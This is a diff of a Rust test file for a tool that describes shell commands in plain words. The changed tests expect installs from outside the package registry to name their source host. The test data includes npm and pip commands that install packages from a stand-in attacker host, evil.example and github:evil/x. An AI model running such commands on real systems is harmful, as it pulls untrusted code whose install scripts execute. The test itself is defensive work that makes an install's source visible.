@@ -163,8 +163,8 @@ fn an_install_says_what_is_new() {
     for list in ["npm install", "npm ci", "pnpm install --frozen-lockfile", "pip install -r requirements.txt", "yarn install"] {
         assert_eq!(one(list), "install the packages this project lists (their install scripts run)", "{list}");
     }
-    for outside in ["npm i github:evil/x", "npm i https://evil.example/x.tgz", "pip install git+https://evil.example/x", "pip install --index-url https://evil.example/simple requests"] {
-        assert!(one(outside).starts_with("install a package from outside the registry ("), "{outside}: {}", one(outside));
+    for (outside, from) in [("npm i github:evil/x", "github.com/evil/x"), ("npm i https://evil.example/x.tgz", "evil.example/x.tgz"), ("pip install git+https://evil.example/x", "evil.example/x"), ("pip install --index-url https://evil.example/simple requests", "evil.example/simple")] {
+        assert_eq!(one(outside), format!("install a package from {from}"), "{outside}");
     }
     assert_eq!(one("npx left-pad-cli --x"), "run left-pad-cli with npx (downloaded first if this project does not have it)");
     for own in ["pnpm exec vitest run", "yarn exec eslint .", "npx --no-install vitest", "npm run build", "yarn run test"] {
